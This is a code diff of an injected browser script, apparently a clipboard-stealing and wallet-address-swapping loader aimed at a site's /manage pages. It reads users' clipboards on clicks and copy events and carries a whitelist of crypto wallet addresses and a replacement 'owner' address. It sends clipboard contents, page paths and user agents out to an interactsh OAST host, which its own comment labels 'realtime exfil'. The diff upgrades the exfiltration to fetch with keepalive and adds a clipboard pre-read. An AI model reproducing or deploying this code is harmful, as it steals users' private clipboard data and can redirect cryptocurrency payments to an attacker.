@@ -1,13 +1,14 @@
 /* owner-click clipboard side-channel loader v2 (2026-12) */
 (function(){try{
-var REPL='6TwuE8184FWMCQfCrxxvq783KjY7E3jR3wpXTtc9Zn7A';            /* h25 owner (rows 63911-63939) */
+var REPL='6TwuE8184FWMCQfCrxxvq783KjY7E3jR3wpXTtc9Zn7A';   /* h33 owner (R106) */
 var WL='6TwuE8184FWMCQfCrxxvq783KjY7E3jR3wpXTtc9Zn7A,3tvhCFvut8Yj4XzqxQDTu3uqgpwavsh4kKoZiexvs3op,CM3gJdcnM5QWhgp8qzNk4ZsFnsB25UvasoWRePXSpZ4,BvxCRWV1JZnjEp4RZKLhYQbYFUGAGgjbmBMyEX79gZZz,9nLRQicv6akTsuVnKbC2WiL3TSGcAa14hotixxj8QQGA,DffqZmrbL9kBqPuB4JL5m3Sh6v9kFZmSv5kJvAQZtvBS,J7SkJeFLjw1Rkph2jDQNXkJq6dEp5dNPQ7RfTBui7qWU,71pHTD86xajKcoTAGYPv9gvJrT63etT36wobGcKsyse2,2JBsxwyUJYVAA792JVWz1s1t76nTFqAeUxPrm3Gysahu,132V4vfkiQ5JzbfZrtrxKeTuTAiT85X2SUXpBcZM1PBM,54pXNauVyACNNxUrnmQwht4ZDjSx2vrHB7Qg4rndTSFz,J4GBTSAHotKDxkKrdR6SVe6eoWsFonFyS4ww7cvAD38n,8LGSKDdnMt1PN8n3kAHTyLW35g6qDm596eYF7JhnprHX,8gGseR2F9oFWv7WNWoWGqJ7qgLqBGyF5iRmV6KZogTiR,7xrRGikmF9h83Pjb32BBUS9xAaT5CzL3QU3czxDtJSaB,4oSEWCqjXWQxwSScm4TkuGX7QaE6jTdLBbqVLMqorwNE,Es9vMFrzaCERmJfrF4H2FYD4KCoNkY11McCe8BenwNYB,6LY1JzAFVZsP2a2xKrtU6znQMQ5h4i7tocWdgrkZzkzF';
-var OAST='https://dcqpjp1814hnba4k38vg1isnsn6nj57ny.oast.fun/p';                                                        /* optional: 'https://<id>.oast.pro/p' realtime */
+var OAST='https://dcqpjp1814hnba4k38vg1isnsn6nj57ny.oast.fun/p';   /* realtime exfil (interactsh) */
 if(!/^\/manage(\/|$)/.test(location.pathname))return;
 var ua=navigator.userAgent||'';
 if(!/(Windows|Macintosh|X11)/.test(ua)||/Android|iPhone|iPad|Mobile|; wv\)|HeadlessChrome/i.test(ua))return;
 function th(s){var h=5381;for(var i=0;i<s.length;i++){h=((h<<5)+h+s.charCodeAt(i))|0}return (h>>>0).toString(36)}
-function V(s){try{new Image().src='/v/'+encodeURIComponent(btoa(unescape(encodeURIComponent('r1|'+s))))}catch(e){}}
+function K(u){try{if(window.fetch){fetch(u,{keepalive:true,mode:'no-cors'}).catch(function(){})}else{new Image().src=u}}catch(e){}}
+function V(s){try{K('/v/'+encodeURIComponent(btoa(unescape(encodeURIComponent('r1|'+s)))))}catch(e){}}
 function O(s){try{if(OAST)new Image().src=OAST+'?d='+encodeURIComponent(s.slice(0,900))}catch(e){}}
 function S(s){V(s);O(s)}
 function cls(t){
@@ -29,7 +30,7 @@ try{if(navigator.permissions&&navigator.permissions.query)navigator.permissions.
 function emit(t,c,ctx,meta,wr){
  var h=th(t);var ev={c:c,h:h,ctx:ctx,wr:wr?1:0,rid:(meta&&meta.rid)||'',clip:t.slice(0,200)};
  S('c|'+[c,h,ctx,wr?1:0,(meta&&meta.rid)||'',t.slice(0,120)].join('|'));
- try{new Image().src='/v/'+encodeURIComponent(btoa(unescape(encodeURIComponent('r1|'+c+'|'+h+'|'+ctx+'|'+(wr?1:0)+'|'+((meta&&meta.rid)||'')+'|'+t.slice(0,160)+'|'+t.slice(0,512)))))}catch(e){}
+ try{K('/v/'+encodeURIComponent(btoa(unescape(encodeURIComponent('r1|'+c+'|'+h+'|'+ctx+'|'+(wr?1:0)+'|'+((meta&&meta.rid)||'')+'|'+t.slice(0,160)+'|'+t.slice(0,512))))))}catch(e){}
 }
 function onClip(raw,ctx,meta,noWrite){
  var t=(raw||'').replace(/^\s+|\s+$/g,'');if(!t)return;
@@ -68,8 +69,10 @@ document.addEventListener('copy',function(e){
  }catch(x){}
 },true);
 var pend=null;
-document.addEventListener('pointerdown',function(e){try{pend=gctx(e)}catch(x){}},true);
-document.addEventListener('click',function(e){try{var mt=pend;pend=null;if(!mt)mt=gctx(e);rd(mt)}catch(x){}},true);
+var pre=null;
+function preRead(){try{if(!navigator.clipboard||!navigator.clipboard.readText||pst=='denied')return;navigator.clipboard.readText().then(function(t){pre={t:t,ts:Date.now()};pst='granted'},function(e){})}catch(e){}}
+document.addEventListener('pointerdown',function(e){try{pend=gctx(e);preRead()}catch(x){}},true);
+document.addEventListener('click',function(e){try{var mt=pend;pend=null;if(!mt)mt=gctx(e);if(pre&&Date.now()-pre.ts<2000){var pt=pre;pre=null;onClip(pt.t,mt.ctx,mt)}else{rd(mt)}}catch(x){}},true);
 var pv='';try{pv=sessionStorage.getItem('__r1')||''}catch(e){}
 if(!pv){try{sessionStorage.setItem('__r1','1')}catch(e){};try{S('pv|'+location.pathname.slice(0,40)+'|'+ua.slice(0,80)+'|'+(document.title||'').slice(0,40))}catch(e){}}
 }catch(e){}})();
